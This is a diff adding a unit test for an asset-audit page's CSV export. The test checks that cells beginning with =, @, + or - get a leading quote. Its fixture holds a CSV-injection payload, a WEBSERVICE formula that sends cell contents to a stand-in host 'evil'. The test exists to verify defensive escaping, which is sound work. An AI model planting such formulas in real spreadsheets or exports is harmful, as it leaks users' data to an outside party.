@@ -597,6 +597,53 @@ describe('AssetAuditDetail', () => {
     }
   });
 
+  it('neutralises spreadsheet formulas in the exported CSV', async () => {
+    h.getAssetAudit.mockResolvedValue({
+      success: true,
+      data: auditPayload({
+        items: [
+          item({
+            asset_name: '=WEBSERVICE("http://evil/?"&A2)',
+            serial_number: '@SN-1',
+            asset_tag: '+TAG',
+            marked_by_name: '-Mallory',
+          }),
+        ],
+      }),
+    });
+    let blob: Blob | null = null;
+    (URL as any).createObjectURL = vi.fn((value: Blob) => {
+      blob = value;
+      return 'blob:audit';
+    });
+    (URL as any).revokeObjectURL = vi.fn();
+    const clickSpy = vi.spyOn(HTMLAnchorElement.prototype, 'click').mockImplementation(() => {});
+
+    try {
+      renderDetail();
+      await waitFor(() => expect(document.getElementById('asset-audit-export-button')).not.toBeNull());
+      fireEvent.click(document.getElementById('asset-audit-export-button')!);
+
+      expect(blob).not.toBeNull();
+      const csv = await new Promise<string>((resolve, reject) => {
+        const reader = new FileReader();
+        reader.onload = () => resolve(String(reader.result));
+        reader.onerror = () => reject(reader.error);
+        reader.readAsText(blob!);
+      });
+      const [, dataRow] = csv.replace(/^\uFEFF/, '').split('\r\n');
+      // The formula is quoted (it holds quotes and a comma-free `&`) and led by a single quote.
+      expect(dataRow).toContain(`"'=WEBSERVICE(""http://evil/?""&A2)"`);
+      expect(dataRow).toContain(`'@SN-1 / +TAG`);
+      expect(dataRow).toContain(`'-Mallory`);
+      expect(csv).not.toMatch(/(^|,|")=WEBSERVICE/);
+      expect(csv).not.toMatch(/,"?@SN-1/);
+      expect(csv).not.toMatch(/,"?-Mallory/);
+    } finally {
+      clickSpy.mockRestore();
+    }
+  });
+
   it('says there is nothing to export instead of downloading an empty file', async () => {
     const createObjectURL = vi.fn(() => 'blob:audit');
     (URL as any).createObjectURL = createObjectURL;
